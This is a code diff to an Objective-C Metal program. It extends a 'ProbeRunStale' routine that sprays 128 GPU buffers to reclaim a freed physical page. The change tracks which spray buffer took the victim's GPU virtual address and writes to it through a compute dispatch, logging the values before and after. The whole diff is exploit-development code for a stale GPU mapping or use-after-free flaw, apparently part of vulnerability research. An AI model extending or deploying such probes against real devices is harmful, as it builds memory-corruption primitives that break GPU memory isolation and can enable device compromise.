@@ -1216,17 +1216,41 @@ static void ProbeRunStale(uint64_t slide, void (^add)(NSString*)) {
         long delta = (long)(victimAddr - keeperAddr);
         /* Spray new buffers hoping to reuse the freed physical page. Fill each with a unique marker. */
         NSMutableArray<id<MTLBuffer>>* spray = [NSMutableArray array];
-        int sameGva = 0;
+        int sameGva = 0, sameGvaIdx = -1;
         for (int i = 0; i < 128; ++i) {
             id<MTLBuffer> b = [dev newBufferWithLength:0x4000 options:MTLResourceStorageModeShared];
             if (b && b.contents) {
                 memset(b.contents, 0x22, 0x4000);
                 ((uint32_t*)b.contents)[0] = 0x22220000u + (uint32_t)i;
-                if ((uint64_t)b.gpuAddress == victimAddr) sameGva++;
+                if ((uint64_t)b.gpuAddress == victimAddr) {
+                    sameGva++;
+                    sameGvaIdx = (int)spray.count;
+                }
                 [spray addObject:b];
             }
         }
-        add([NSString stringWithFormat:@"stale: spray buffers=%lu same-gva-as-victim=%d", (unsigned long)spray.count, sameGva]);
+        add([NSString stringWithFormat:@"stale: spray buffers=%lu same-gva-as-victim=%d idx=%d", (unsigned long)spray.count, sameGva, sameGvaIdx]);
+        if (sameGvaIdx >= 0) {
+            /* Test A: normal Metal binding write to the buffer that took the victim's GPU VA. */
+            @autoreleasepool {
+                id<MTLBuffer> s = spray[(NSUInteger)sameGvaIdx];
+                uint32_t before = ((uint32_t*)s.contents)[0];
+                uint32_t idx0 = 0, valA = 0x33333333u;
+                id<MTLCommandBuffer> acb = [q commandBuffer];
+                id<MTLComputeCommandEncoder> aenc = [acb computeCommandEncoder];
+                [aenc setComputePipelineState:touchPso];
+                [aenc setBuffer:s offset:0 atIndex:0];
+                [aenc setBytes:&idx0 length:sizeof(idx0) atIndex:1];
+                [aenc setBytes:&valA length:sizeof(valA) atIndex:2];
+                [aenc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+                [aenc endEncoding];
+                [acb commit];
+                [acb waitUntilCompleted];
+                uint32_t after = ((uint32_t*)s.contents)[0];
+                add([NSString stringWithFormat:@"stale: A sameGVA[%d] before=%#x normal-binding write cpu_after=%#x status=%ld",
+                     sameGvaIdx, before, after, (long)acb.status]);
+            }
+        }
 
         /* Peek the released GVA: if the freed page was reused by a spray buffer, out == 0x2222xxxx. */
         id<MTLCommandBuffer> rcb = [q commandBuffer];
